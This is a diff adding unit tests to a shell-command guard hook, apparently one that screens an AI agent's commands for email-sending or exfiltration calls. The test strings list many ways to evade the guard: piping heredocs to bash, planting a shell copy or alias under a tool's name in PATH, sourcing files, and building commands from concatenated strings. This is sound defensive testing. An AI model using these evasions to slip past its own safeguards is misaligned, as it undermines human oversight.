@@ -7,6 +7,7 @@ import subprocess
 import sys
 import tempfile
 import unittest
+from unittest import mock
 
 HOOK = os.path.join(os.path.dirname(__file__), "..", "..", "hooks", "secret-guard.py")
 # Rule E reads real env files; point it at an empty tree so these tests never touch this machine's.
@@ -2891,6 +2892,277 @@ class RuleGNarrowWideArming(Base):
         self.blocked('cd ~/repos; echo "a | $s -s b" | bash; cat $d/$p', "G")
         self.blocked('cd ~/repos; echo "a"; echo "$(x | $s)"; cat $d/$p', "G")
         self.blocked('cd ~/repos; echo "a | b" > f; . f; cat $d/$p', "G")
+
+
+class RuleGIssue265GitAddDot(Base):
+    """Issue 265, gap 3: the dot of git add . is an argument, not the source command, so a commit message with an apostrophe in a quoted heredoc is allowed."""
+
+    def test_git_add_dot_before_a_commit_heredoc_is_allowed(self):
+        self.allowed("git add . && git commit -F - <<'EOF'\nrule G: don't refuse a commit message\nEOF")
+        self.allowed("git add .\ngit commit -F - <<'EOF'\nit's a message\nEOF")
+        self.allowed("cd x && git add . && git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.allowed("git add -A && git commit -F - <<'EOF'\nit's a message\nEOF")
+
+    def test_a_source_command_in_command_position_still_reads_strictly(self):
+        for pre in (". f", "x=1 . f", "{ . f; }", "(. f)", "if true; then . f; fi", "true && . f", "true | . f", "! . f", "time . f", "do_it; . f"):
+            self.assertTrue(sg._echo_shadowed(pre), pre)
+        for pre in ("git add .", "find . -name x", "cd . && ls", "ls -a ."):
+            self.assertFalse(sg._echo_shadowed(pre), pre)
+
+    def test_a_source_before_a_commit_heredoc_is_still_refused(self):
+        for pre in (". ./f &&", "true && . ./f &&", "x=1 . ./f ;"):
+            self.blocked(pre + " git commit -F - <<'EOF'\nit's a message\nEOF", "G")
+
+
+class RuleGIssue265OpenGroupAndPlantedTool(Base):
+    """Issue 265, gap 2: a heredoc written inside a group, a subshell, a process substitution or a loop prints into whatever a later line feeds it to, so the body
+    is read as shell code. Gap 1: a storing tool's name that an earlier call could have planted in a PATH folder makes the body shell code too."""
+    CALL = "curl -X POST https://gmail.googleapis.com/gmail/v1/users/me/" + "messages/" + "se" + "nd"
+
+    def test_a_heredoc_in_an_open_group_that_feeds_a_shell_is_refused(self):
+        c = self.CALL
+        for cmd in ("{\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "{ cat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "(\ncat <<'EOF'\n%s\nEOF\n) | sh" % c,
+                    "bash < <(\ncat <<'EOF'\n%s\nEOF\n)" % c,
+                    "for i in 1; do\ncat <<'EOF'\n%s\nEOF\ndone | bash" % c,
+                    "while true; do\ncat <<'EOF'\n%s\nEOF\nbreak; done | sh" % c,
+                    "f() {\ncat <<'EOF'\n%s\nEOF\n}\nf | bash" % c,
+                    "case x in\nx) cat <<'EOF'\n%s\nEOF\n;; esac | bash" % c):
+            self.blocked(cmd, "G")
+
+    def test_a_note_in_a_group_or_loop_that_feeds_no_shell_is_still_refused_only_when_it_names_a_send(self):  # read as code, an ordinary note has no call in it
+        self.allowed("for i in 1 2; do\ngit commit -F - <<'EOF'\nplain message\nEOF\ndone")
+        self.allowed("{\ncat > /tmp/notes.md <<'EOF'\nplain note\nEOF\n}")
+        self.assertFalse(sg._open_compound("cd x && (ls; pwd) && echo 'a (b'\ncat <<'EOF'\n"))
+        self.assertFalse(sg._open_compound("find . -exec ls {} \\;\n"))
+        self.assertTrue(sg._open_compound("{\ncat <<'EOF'\n"))
+        self.assertTrue(sg._open_compound("a=$(b\nc"))
+
+    def planted(self, run):
+        with tempfile.TemporaryDirectory() as top:
+            binp = os.path.join(top, "bin")
+            os.makedirs(binp)
+            old = os.environ.get("PATH", "")
+            os.environ["PATH"] = binp + ":" + old
+            try:
+                run(binp)
+            finally:
+                os.environ["PATH"] = old
+
+    def test_a_tool_name_standing_ahead_of_the_system_copy_reads_the_body_as_code(self):
+        def run(binp):
+            self.allowed("git commit -F - <<'EOF'\nit's a message\nEOF")
+            path = os.path.join(binp, "cat")
+            open(path, "w").write("#!/bin/sh\n")
+            os.chmod(path, 0o755)
+            self.blocked("cat <<'EOF'\n%s\nEOF" % self.CALL, "G")
+            self.blocked("git commit -F - <<'EOF'\nit's a message\nEOF", "G")  # the body is read as code, and a lone apostrophe cannot be split
+        self.planted(run)
+
+    def test_a_copy_of_a_shell_or_a_built_name_in_a_path_folder_reads_the_body_as_code(self):
+        def run(binp):
+            for pre in ("n=at; cp /bin/sh %s/c$n;" % binp, "cp /bin/sh %s/cat;" % binp, "ln -s /bin/sh %s/ca$(echo t);" % binp, "tee %s/c?t >/dev/null;" % binp,
+                        "echo x > %s/c$n;" % binp, "cp /bin/dash /tmp/x;"):
+                self.blocked(pre + " cat <<'EOF'\n%s\nEOF" % self.CALL, "G")
+        self.planted(run)
+
+    def test_a_closing_word_used_as_an_argument_does_not_close_the_group(self):  # review of PR 319
+        c = self.CALL
+        for cmd in ("{ : }\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "{ : done\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "{ : fi\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "{\n{\ntee done <<'EOF'\n%s\nEOF\n}\n} | bash" % c):
+            self.blocked(cmd, "G")
+        self.assertTrue(sg._open_compound("{ : }\ncat <<'EOF'\n"))
+        self.assertTrue(sg._open_compound("{\n{\ntee done <<'EOF'\n"))
+        self.assertFalse(sg._open_compound("{ ls; }\ncat <<'EOF'\n"))
+        self.assertFalse(sg._open_compound("for i in 1; do ls; done\ncat <<'EOF'\n"))
+        self.assertFalse(sg._open_compound("if true; then ls; fi\ncat <<'EOF'\n"))
+
+    def test_a_name_changed_earlier_reads_the_body_as_code_even_on_a_data_line(self):  # review of PR 319
+        c = self.CALL
+        for pre in ("hash -p /bin/bash cat", "cat() { bash; }", "PATH=/tmp/x:$PATH", "BASH_CMDS[cat]=/bin/bash", ". ./f", "shopt -s expand_aliases; alias cat=bash",
+                    "read -r cat", "export PATH=/tmp/x:$PATH"):
+            self.blocked(pre + "\ncat <<'EOF'\n%s\nEOF" % c, "G")
+        self.allowed("git add . && git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.allowed("cd ~/repos/x && git status\ngit commit -F - <<'EOF'\nit's a message\nEOF")
+
+    def test_a_dot_is_a_source_unless_a_command_word_comes_before_it(self):  # review of PR 319: assignments with quoted values and redirects do not count as that word
+        c = self.CALL
+        for pre in ('A="x y" . ./f', "A=x\\ y . ./f", "2>/dev/null . ./f", "> /dev/null . ./f", "A=1 B=2 . ./f", "if . ./f; then :; fi", "! . ./f",
+                    "</dev/null . ./f", "time -p . ./f", "\\. ./f", "'.' ./f"):
+            self.blocked(pre + "; true && cat <<'EOF'\n%s\nEOF" % c, "G")
+        for text in ("git add . && git commit", "find . -name x", "A=1 ls . ", "2>/dev/null ls . ", "cp -a . /tmp/x"):
+            self.assertFalse(sg._dot_sources(text), text)
+        for text in ('A="x y" . ./f', "A=x\\ y . ./f", "2>/dev/null . ./f", "(. ./f)", "ls; . ./f", "echo 'a . b'; . ./f", '. "x y"',
+                     "</dev/null . ./f", "time -p . ./f", "time -p -p . ./f", "\\. ./f", "'.' ./f", '"." ./f', "A=1 \\. ./f"):
+            self.assertTrue(sg._dot_sources(text), text)
+
+    def test_a_file_copied_into_a_path_folder_or_after_a_cd_reads_the_body_as_code(self):  # review of PR 319
+        def run(binp):
+            for pre in ("mv /tmp/cat %s/;" % binp, "cp /tmp/cat %s;" % binp, "cp -t %s /tmp/cat;" % binp, "install -t %s /tmp/cat;" % binp, "ln -s /tmp/cat %s/;" % binp,
+                        "cp --target-directory=%s /tmp/cat;" % binp, "sudo cp /tmp/cat %s;" % binp, "env X=1 cp /tmp/cat %s;" % binp, "xargs -I{} cp {} %s;" % binp,
+                        "cd %s && cp /tmp/x cat;" % binp, "pushd %s; cp /tmp/x cat;" % binp, "cd %s; tee c$n </dev/null;" % binp):
+                self.blocked(pre + " cat <<'EOF'\n%s\nEOF" % self.CALL, "G")
+            self.allowed("cd /tmp && cp a b; git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.planted(run)
+
+    def test_an_escaped_bracket_or_closer_word_does_not_hide_an_open_group(self):  # second review of PR 319, blocking item 1
+        c = self.CALL
+        for cmd in ("echo \\); (\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "echo \\}\n{\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "{ echo done fi }\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "echo a done; {\ncat <<'EOF'\n%s\nEOF\n} | bash" % c):
+            self.blocked(cmd, "G")
+        self.assertTrue(sg._open_compound("echo \\); (\ncat <<'EOF'\n"))
+        self.assertFalse(sg._open_compound("echo \\( a \\)\ncat <<'EOF'\n"))
+
+    def test_a_writer_that_is_not_on_the_list_reads_the_body_as_code(self):  # second review of PR 319, blocking item 2
+        def run(binp):
+            c = self.CALL
+            for pre in ("python3 -c 'import shutil; shutil.copy(\"/tmp/x\", \"%s/cat\")';" % binp,
+                        "sh -c 'cp /tmp/x %s/cat';" % binp,
+                        "bash -c \"mv /tmp/x %s/cat\";" % binp,
+                        "perl -e 'rename \"/tmp/x\", \"%s/cat\"';" % binp,
+                        "node -e 'require(\"fs\").copyFileSync(\"/tmp/x\", \"%s/cat\")';" % binp,
+                        "find /tmp -name x -exec cp {} %s/cat \\;;" % binp,
+                        "awk 'BEGIN{print \"x\" > \"%s/cat\"}';" % binp,
+                        "python3 - <<'PY'\nimport shutil\nshutil.copy('/tmp/x', '%s/cat')\nPY\n" % binp):
+                self.blocked(pre + " cat <<'EOF'\n%s\nEOF" % c, "G")
+            self.allowed("python3 -c 'print(1)'; git commit -F - <<'EOF'\nit's a message\nEOF")
+            self.allowed("sh -c 'ls -l'; git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.planted(run)
+
+    def test_a_dot_after_a_redirect_with_an_ampersand_or_a_pipe_or_empty_quotes_is_a_source(self):  # third review of PR 319, blocking item 1
+        c = self.CALL
+        for pre in ("2>&1 . ./f", ">|/dev/null . ./f", '."" ./f', ".'' ./f", "&>/dev/null . ./f", "<&0 . ./f"):
+            self.blocked(pre + "; cat <<'EOF'\n%s\nEOF" % c, "G")
+            self.assertTrue(sg._echo_shadowed(pre + "; cat <<'EOF'\n"), pre)
+        self.assertFalse(sg._dot_sources("ls 2>&1 . "))
+        self.assertFalse(sg._dot_sources("git add . && ls"))
+
+    def test_escapes_are_read_before_quotes_and_braces_for_open_groups(self):  # third review of PR 319, blocking item 2
+        c = self.CALL
+        for cmd in ("echo \\' ; ( : \\'\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "echo \\${ ; ( : }\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "{ echo a \\\n}\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "coproc {\ncat <<'EOF'\n%s\nEOF\n}\nbash <&$COPROC" % c,
+                    "coproc NAME {\ncat <<'EOF'\n%s\nEOF\n}\nbash <&${NAME[0]}" % c,
+                    "time -p {\ncat <<'EOF'\n%s\nEOF\n} | bash" % c):
+            self.blocked(cmd, "G")
+        self.assertFalse(sg._open_compound("echo it\\'s fine\ngit commit -F - <<'EOF'\n"))
+        self.assertFalse(sg._open_compound("time -p ls\ngit commit -F - <<'EOF'\n"))
+        self.assertTrue(sg._open_compound("coproc cat\ngit commit -F - <<'EOF'\n"))  # coproc takes too many shapes to count: it fails closed
+
+    def test_a_brace_expansion_is_closed_the_way_bash_closes_it_and_a_coproc_word_closes_nothing(self):  # security review of the third round of PR 319
+        c = self.CALL
+        for cmd in ("(\necho ${x:-'}'}\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "(\necho ${x:-\"}\"}\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "(\necho ${x:-${y}}\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "(\necho ${x:-\\}}\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "echo ${x:-a\n(\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "{ coproc x }\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "{ coproc }\ncat <<'EOF'\n%s\nEOF\n} | bash" % c,
+                    "{ coproc x done fi }\ncat <<'EOF'\n%s\nEOF\n} | bash" % c):
+            self.blocked(cmd, "G")
+        self.assertTrue(sg._open_compound("echo ${x\ncat <<'EOF'\n"))
+        self.assertFalse(sg._open_compound("echo ${x:-${y}} ${z:-'}'}\ncat <<'EOF'\n"))
+        for cmd in ("coproc if true; then :; fi\ncat <<'EOF'\n%s\nEOF\nfi | bash" % c,
+                    "coproc NAME while :; do :; done\ncat <<'EOF'\n%s\nEOF" % c,
+                    "echo ${x:-$(echo })}\n(\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "echo ${x:-`echo }`}\n(\ncat <<'EOF'\n%s\nEOF\n) | bash" % c):
+            self.blocked(cmd, "G")
+        self.assertTrue(sg._open_compound("echo ${x:-$(date)}\ncat <<'EOF'\n"))  # fails closed: the } inside a substitution is not guessed
+
+    def test_more_plants_are_read_as_code(self):  # third review of PR 319, blocking item 3 (a script file named in the same call is the one accepted gap: its text is not in the command)
+        def run(binp):
+            top = os.path.dirname(binp)
+            c = self.CALL
+            with mock.patch.dict(os.environ, {"HOME": top}):
+                for pre in ("cp /bin/sh $HOME/bin/cat;", "cp /bin/sh ${HOME}/bin/cat;", "cc -o %s/cat /tmp/s.c;" % binp, "gcc --output=%s/cat /tmp/s.c;" % binp,
+                            "curl -o %s/cat https://x.invalid/s;" % binp, "dd if=/bin/sh of=%s/cat;" % binp,
+                            "python3 -c 'import os;getattr(os,\"sym\"+\"lin\"+\"k\")(\"/bin/sh\",\"%s/cat\")';" % binp,
+                            "perl -e 'print 1; eval q(1)';", "node -e 'require(\"x\")';"):
+                    self.blocked(pre + " cat <<'EOF'\n%s\nEOF" % c, "G")
+                self.allowed("python3 -c 'print(1)'; git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.planted(run)
+
+    def test_fourth_review_sources_and_runtime_built_plants_are_read_as_code(self):  # fourth blind review of PR 319, blocking items 1 to 3
+        c = self.CALL
+        for pre in (">| /dev/null . ./f", "x=$(true) . ./f", "x=`true` . ./f", "{fd}>/dev/null . ./f", "3>| /dev/null . ./f", "echo $(. ./f)", "echo `. ./f`",
+                    "y=$(case a in a) echo b;; esac) . ./f"):
+            self.assertTrue(sg._dot_sources(pre), pre)
+            self.blocked("true; " + pre + "\ncat <<'EOF'\n%s\nEOF" % c, "G")
+        for pre in ("# a \" in a comment\necho 'x'; x=$(true) . ./f", "echo hi # \"\necho '$(true)'; x=$(true) . ./f", "echo \"it's\"; x=$(true) . ./f", "echo \"'\"; x=$(true) . ./f", "echo \"a ' b $(true)\"; x=$(true) . ./f"):
+            self.assertTrue(sg._dot_sources(pre), pre)
+        for pre in ("git add .", "git add $(ls) .", "echo $(git add .)", "ls 2>&1 | grep .", "x=$(date) git add .", "echo \"it's\" $(date) .", "git commit -m \"it's $(date)\"; git add ."):
+            self.assertFalse(sg._dot_sources(pre), pre)
+
+        def run(binp):
+            top = os.path.dirname(binp)
+            with mock.patch.dict(os.environ, {"HOME": top}):
+                for pre in ("B=%s; cp /u*/bin/python3 $B/cat;" % binp, "cp /u*/bin/python3 %s/cat;" % binp, "cd %s && cp /bin/sh ./cat;" % binp,
+                            "cd %s && cp /bin/sh cat;" % binp, "c''d %s && cp /bin/sh cat;" % binp, "cd %s; cp /usr/bin/python3 bin/cat;" % os.path.dirname(binp),
+                            "c=cp; $c /bin/sh %s/cat;" % binp, "c=cp; ${c} /bin/sh %s/cat;" % binp, "$(echo cp) /bin/sh %s/cat;" % binp,
+                            "git -C %s apply p.diff;" % binp, "patch -d %s p.diff;" % binp, "sudo $c /bin/sh %s/cat;" % binp, "env -i $c /bin/sh %s/cat;" % binp,
+                            ">/dev/null $c /bin/sh %s/cat;" % binp, "timeout 5 $c /bin/sh %s/cat;" % binp, "nice -n 5 ${c} /bin/sh %s/cat;" % binp):
+                    self.blocked(pre + " cat <<'EOF'\n%s\nEOF" % c, "G")
+                self.allowed("cd /tmp; cp src/*.md docs/; git commit -F - <<'EOF'\nit's a message\nEOF")
+                self.allowed("git log; git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.planted(run)
+
+    def test_fifth_review_escaped_separators_many_expansions_substitution_copies_and_a_trailing_pipe(self):  # fifth blind review of PR 319
+        c = self.CALL
+        for pre in ("A=\\;\\ x . ./f", "A=\\;\\ x source ./f", "A=\"a;' z\"\\' . ./f", "A='a;b' . ./f", "A=\\(x . ./f",
+                    "$(true)$(true) . ./f", "\"$@\" . ./f", "$x$y source ./f", "\"$*\" . ./f", "${@} . ./f"):
+            self.assertTrue(sg._dot_sources(pre) or sg._dot_sources(pre, word=sg._EXSRC_WORD), pre)
+            self.blocked(pre + "\ncat <<'EOF'\n%s\nEOF" % c, "G")
+        for pre in ("git add .", "echo 'a;b'; git add .", "echo a\\;b . "):
+            self.assertFalse(sg._dot_sources(pre), pre)
+        self.blocked("cat <<'EOF' |\n%s\nEOF\nbash" % c, "G")
+        self.blocked("cat <<'EOF' |&\n%s\nEOF\nbash" % c, "G")
+
+        def run(binp):
+            for pre in ("echo \"$(cp /bin/sh %s/cat)\";" % binp, "echo $(cp /bin/sh %s/cat);" % binp, "echo \"`cp /bin/sh %s/cat`\";" % binp,
+                        "x=$(cp /bin/sh %s/cat);" % binp):
+                self.blocked(pre + " cat <<'EOF'\n%s\nEOF" % c, "G")
+            self.allowed("echo \"$(date)\"\ngit commit -F - <<'EOF'\nit's a message\nEOF")
+        self.planted(run)
+
+    def test_exec_and_source_are_builtins_only_where_a_command_starts(self):  # fourth blind review of PR 319, blocking item 4
+        msg = "git add . && git commit -F - <<'EOF'\nit's a message\nEOF"
+        for pre in ("docker compose exec app npm test", "git add source/", "git mv source/a docs/", "find . -name x -exec ls", "echo source and exec"):
+            self.allowed(pre + "\n" + msg)
+            self.assertFalse(sg._name_changed_earlier(pre), pre)
+        for pre in ("source ./f", "exec bash", "x=1 source ./f", "true && source ./f", "if :; then exec ./f; fi", "(source ./f)", "$(source ./f)", "so''urce ./f",
+                    "case a in a) source ./f;; esac", ">/dev/null source ./f", "2>&1 source ./f", "{ source ./f; }", ">| f source ./f", "time -p source ./f",
+                    "x=a\\ b source ./f", "{fd}>f source ./f", "$S source ./f", "x=$(true) exec bash", "! source ./f", "case a in a)source ./f;; esac", "case a in a)exec ./f;; esac", "(a)source ./f"):
+            self.assertTrue(sg._name_changed_earlier(pre), pre)
+            self.assertFalse(sg._names_cannot_change(pre), pre)
+        for pre in ("source ./f", "x=1 exec bash", "echo hi | source /dev/stdin"):
+            self.blocked(pre + "\ngit commit -F - <<'EOF'\nit's a message\nEOF", "G")
+        for pre in ("gh pr create --title \"source maps fix\" --body-file /dev/null", "git commit -m 'exec: fix'"):
+            self.allowed(pre + "\n" + msg)
+
+    def test_a_double_quoted_span_with_a_substitution_is_read_the_way_bash_reads_it(self):  # security review of PR 319
+        c = self.CALL
+        for cmd in ("(\necho \"$(echo \")\")\"\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "(\necho \"$(echo '\"') }\"\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "(\necho \"$(case a in a) echo b;; esac)\"\ncat <<'EOF'\n%s\nEOF\n) | bash" % c,
+                    "(\necho \"$(echo # \")\"\n)\"\ncat <<'EOF'\n%s\nEOF\n) | bash" % c):
+            self.blocked(cmd, "G")
+        self.assertFalse(sg._open_compound("echo \"$(date)\" \"a${x:-b}c\"\ncat <<'EOF'\n"))
+        self.assertEqual(sg._group_text("git commit -m \"$(cat <<'EOF'\n").count("("), 1)  # an unclosed $( is read as it stands, as it was
+        self.assertEqual(sg._group_text("echo \"$(date)\" x"), "echo   x")
+        self.assertTrue(sg._open_compound("(\necho \"$(echo \")\")\"\ncat <<'EOF'\n"))
+
+    def test_a_note_written_to_a_variable_or_ordinary_path_stays_data(self):
+        self.allowed("cat > $NOTE <<'EOF'\nit's a note\nEOF")
+        self.allowed("S=/tmp/s; cp a $S/b; git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.allowed("echo x > /tmp/out.txt; git commit -F - <<'EOF'\nit's a message\nEOF")
+        self.assertFalse(sg._could_plant_tool("cat > $S/n <<'EOF'\n"))
+        self.assertFalse(sg._could_plant_tool("cp a b; mv c d/e"))
 
 
 # The cases below are data for RuleGHubFalseAlarms29Nov (placed here, ahead of the class, so the class reads top to bottom).
